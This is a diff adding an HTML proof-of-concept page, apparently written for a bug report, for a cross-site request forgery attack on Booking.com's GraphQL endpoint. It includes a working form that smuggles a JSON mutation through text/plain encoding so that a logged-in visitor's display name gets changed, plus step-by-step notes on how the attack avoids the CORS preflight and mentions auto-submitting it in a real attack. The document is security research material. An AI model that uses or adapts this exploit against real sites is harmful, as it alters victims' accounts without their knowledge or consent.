@@ -1,0 +1,47 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Booking.com CSRF PoC - hak_sec</title>
+  <style>
+    body { font-family: monospace; max-width: 700px; margin: 40px auto; padding: 0 20px; }
+    .btn { padding: 12px 24px; font-size: 16px; cursor: pointer; background: #003580; color: #fff; border: none; border-radius: 4px; }
+    .btn:hover { background: #00224f; }
+    pre { background: #f4f4f4; padding: 12px; overflow-x: auto; border: 1px solid #ddd; }
+    .warn { color: #c00; }
+  </style>
+</head>
+<body>
+  <h1>CSRF PoC: updateProfileData</h1>
+  <p>Researcher: <strong>hak_sec</strong></p>
+  <p>Target: <code>www.booking.com/dml/graphql</code></p>
+  <p class="warn">This page changes the victim's displayName to "CSRF-Pwned-haksec" via a cross-origin text/plain form POST.</p>
+
+  <h2>How it works</h2>
+  <ol>
+    <li>Victim is logged into Booking.com in this browser</li>
+    <li>Victim visits this page (hosted on attacker domain)</li>
+    <li>Click the button below (or auto-submit fires on real attack)</li>
+    <li>Browser POSTs to booking.com/dml/graphql with text/plain</li>
+    <li>No CORS preflight because text/plain is a "simple" Content-Type</li>
+    <li>Browser sends session cookies automatically</li>
+    <li>GraphQL endpoint parses JSON from text/plain body</li>
+    <li>Mutation executes, victim's displayName changes</li>
+  </ol>
+
+  <h2>Execute</h2>
+  <p>Open DevTools Network tab first, then click:</p>
+
+  <form id="csrf-form" action="https://www.booking.com/dml/graphql?lang=en-gb" method="POST" enctype="text/plain" target="csrf-frame">
+    <input type="hidden" name='{"operationName":"CsrfPoC","variables":{"input":{"personalData":{"displayName":"CSRF-Pwned-haksec"}}},"query":"mutation CsrfPoC($input: UpdateProfileDataInput!) { updateProfileData(input: $input) { success } }","x":"' value='"}'>
+    <button type="submit" class="btn">Send CSRF (updateProfileData)</button>
+  </form>
+
+  <br>
+  <h3>Response</h3>
+  <iframe name="csrf-frame" width="100%" height="200" style="border:1px solid #ccc;"></iframe>
+
+  <h2>Request body sent</h2>
+  <pre>{"operationName":"CsrfPoC","variables":{"input":{"personalData":{"displayName":"CSRF-Pwned-haksec"}}},"query":"mutation CsrfPoC($input: UpdateProfileDataInput!) { updateProfileData(input: $input) { success } }","x":"="}</pre>
+  <p>The trailing <code>"x":"="</code> is an artifact of text/plain form encoding. JSON parsers ignore the extra field.</p>
+</body>
+</html>
